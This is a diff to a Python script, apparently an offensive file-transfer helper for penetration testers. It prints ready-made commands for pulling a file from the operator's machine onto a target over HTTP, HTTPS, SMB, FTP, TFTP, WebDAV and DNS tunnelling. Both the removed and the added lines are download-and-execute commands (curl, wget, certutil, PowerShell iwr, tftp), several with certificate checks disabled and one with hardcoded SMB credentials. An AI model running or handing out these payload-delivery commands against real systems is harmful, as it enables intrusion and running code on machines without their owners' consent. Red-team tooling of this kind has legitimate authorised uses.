@@ -259,55 +259,67 @@ def main():
             print(f"  {BM}▶ HTTP ({target_os}):{NC_COLOR}")
             url = f"http://{local_ip}:{ports['HTTP']}/{enc}"
             if target_os == "linux":
-                print(f"    {BC}curl -fsSL \"{url}\" -o \"{filename}\" && chmod +x \"{filename}\" && ./\"{filename}\"{NC_COLOR}")
-                print(f"    {BC}wget -q --show-progress -O \"{filename}\" \"{url}\" && chmod +x \"{filename}\" && ./\"{filename}\"{NC_COLOR}")
+                print(f"    {BC}curl -fsSL \"{url}\" -o \"{filename}\"{NC_COLOR}")
+                print(f"    {BC}wget -q --show-progress -O \"{filename}\" \"{url}\"{NC_COLOR}")
             else:
-                print(f"    {BC}certutil -urlcache -split -f \"{url}\" \"{filename}\" && timeout /t 2 >nul && .\\\"{filename}\"{NC_COLOR}")
-                print(f"    {BC}curl.exe \"{url}\" -o \"{filename}\" && timeout /t 2 >nul && .\\\"{filename}\"{NC_COLOR}")
-                print(f"    {BC}PowerShell -Command \"iwr '{url}' -OutFile '{filename}'; Start-Sleep -s 2; .\\'{filename}'\"{NC_COLOR}")
+                print(f"    {BC}certutil -urlcache -split -f \"{url}\" \"{filename}\"{NC_COLOR}")
+                print(f"    {BC}curl.exe \"{url}\" -o \"{filename}\"{NC_COLOR}")
+                print(f"    {BC}PowerShell -Command \"iwr '{url}' -OutFile '{filename}'\"{NC_COLOR}")
 
         if proto_choice in ["HTTPS", "ALL"]:
             print(f"  {BM}▶ HTTPS ({target_os}):{NC_COLOR}")
             url = f"https://{local_ip}:{ports['HTTPS']}/{enc}"
             if target_os == "linux":
-                print(f"    {BC}curl -k -fsSL \"{url}\" -o \"{filename}\" && chmod +x \"{filename}\" && ./\"{filename}\"{NC_COLOR}")
-                print(f"    {BC}wget --no-check-certificate -q --show-progress -O \"{filename}\" \"{url}\" && chmod +x \"{filename}\" && ./\"{filename}\"{NC_COLOR}")
+                print(f"    {BC}curl -k -fsSL \"{url}\" -o \"{filename}\"{NC_COLOR}")
+                print(f"    {BC}wget --no-check-certificate -q --show-progress -O \"{filename}\" \"{url}\"{NC_COLOR}")
             else:
-                print(f"    {BC}curl.exe -k \"{url}\" -o \"{filename}\" && timeout /t 2 >nul && .\\\"{filename}\"{NC_COLOR}")
-                print(f"    {BC}PowerShell -Command \"[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12; [Net.ServicePointManager]::ServerCertificateValidationCallback = {{$true}}; iwr '{url}' -OutFile '{filename}'; Start-Sleep -s 2; .\\'{filename}'\"{NC_COLOR}")
+                print(f"    {BC}curl.exe -k \"{url}\" -o \"{filename}\"{NC_COLOR}")
+                print(f"    {BC}PowerShell -Command \"[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12; [Net.ServicePointManager]::ServerCertificateValidationCallback = {{$true}}; iwr '{url}' -OutFile '{filename}'\"{NC_COLOR}")
 
         if proto_choice in ["SMB", "ALL"]:
             print(f"  {BM}▶ SMB ({target_os}):{NC_COLOR}")
             if target_os == "linux":
-                print(f"    {BC}smbclient \"//{local_ip}/share\" -c \"get {filename}\" && chmod +x \"{filename}\" && ./\"{filename}\"{NC_COLOR}")
+                print(f"    {BC}smbclient \"//{local_ip}/share\" -c \"get {filename}\"{NC_COLOR}")
             else:
-                print(f"    {BC}net use \\\\{local_ip}\\share /user:smbuser smbpass; cmd.exe /c \"copy \\\\{local_ip}\\share\\{filename} . && timeout /t 2 >nul && .\\{filename}\"{NC_COLOR}")
+                print(f"    {BC}net use \\\\{local_ip}\\share /user:smbuser smbpass{NC_COLOR}")
+                print(f"    {BC}cmd.exe /c \"copy \\\\{local_ip}\\share\\{filename} .\"{NC_COLOR}")
 
         if proto_choice in ["FTP", "ALL"]:
             print(f"  {BM}▶ FTP ({target_os}):{NC_COLOR}")
             url = f"ftp://{local_ip}:{ports['FTP']}/{enc}"
             if target_os == "linux":
-                print(f"    {BC}curl -u anonymous: \"{url}\" -o \"{filename}\" && chmod +x \"{filename}\" && ./\"{filename}\"{NC_COLOR}")
+                print(f"    {BC}curl -u anonymous: \"{url}\" -o \"{filename}\"{NC_COLOR}")
             else:
-                print(f"    {BC}PowerShell -Command \"(New-Object System.Net.WebClient).DownloadFile('{url}', '{filename}'); Start-Sleep -s 2; .\\'{filename}'\"{NC_COLOR}")
+                print(f"    {BC}PowerShell -Command \"(New-Object System.Net.WebClient).DownloadFile('{url}', '{filename}')\"{NC_COLOR}")
 
         if proto_choice in ["TFTP", "ALL"]:
             print(f"  {BM}▶ TFTP ({target_os}):{NC_COLOR}")
             if target_os == "linux":
-                print(f"    {BC}tftp {local_ip} -c get \"{filename}\" && chmod +x \"{filename}\" && ./\"{filename}\"{NC_COLOR}")
+                print(f"    {BC}tftp {local_ip} -c get \"{filename}\"{NC_COLOR}")
             else:
-                print(f"    {BC}tftp -i {local_ip} GET \"{filename}\" && timeout /t 2 >nul && .\\\"{filename}\"{NC_COLOR}")
+                print(f"    {BC}tftp -i {local_ip} GET \"{filename}\"{NC_COLOR}")
 
         if proto_choice in ["WebDAV", "ALL"]:
             print(f"  {BM}▶ WebDAV ({target_os}):{NC_COLOR}")
             if target_os == "linux":
-                print(f"    {BC}curl -s \"http://{local_ip}:{ports['WEBDAV']}/{enc}\" -o \"{filename}\" && chmod +x \"{filename}\" && ./\"{filename}\"{NC_COLOR}")
+                print(f"    {BC}curl -s \"http://{local_ip}:{ports['WEBDAV']}/{enc}\" -o \"{filename}\"{NC_COLOR}")
             else:
-                print(f"    {BC}cmd.exe /c \"copy \\\\{local_ip}@{ports['WEBDAV']}\\DavWWWRoot\\{filename} . && timeout /t 2 >nul && .\\{filename}\"{NC_COLOR}")
+                print(f"    {BC}cmd.exe /c \"copy \\\\{local_ip}@{ports['WEBDAV']}\\DavWWWRoot\\{filename} .\"{NC_COLOR}")
 
         if proto_choice in ["DNS", "ALL"]:
             print(f"  {BM}▶ DNS/dnscat2 ({target_os}):{NC_COLOR}")
             print(f"    {BC}dnscat2 --dns server={local_ip},port=53 (In session: download \"{filename}\"){NC_COLOR}")
+
+        print(f"  {BM}▶ Run after download ({target_os}):{NC_COLOR}")
+        if target_os == "linux":
+            print(f'    {BC}chmod +x "{filename}"{NC_COLOR}')
+            print(f'    {BC}./"{filename}"{NC_COLOR}')
+        else:
+            print(f"    {DIM}CMD:{NC_COLOR}")
+            print(f'    {BC}".\\{filename}"{NC_COLOR}')
+            ps_filename = filename.replace("'", "''")
+            print(f"    {DIM}PowerShell:{NC_COLOR}")
+            print(f"    {BC}& '.\\{ps_filename}'{NC_COLOR}")
 
         if proto_choice == "NC":
             # NC is handled sequentially in the foreground
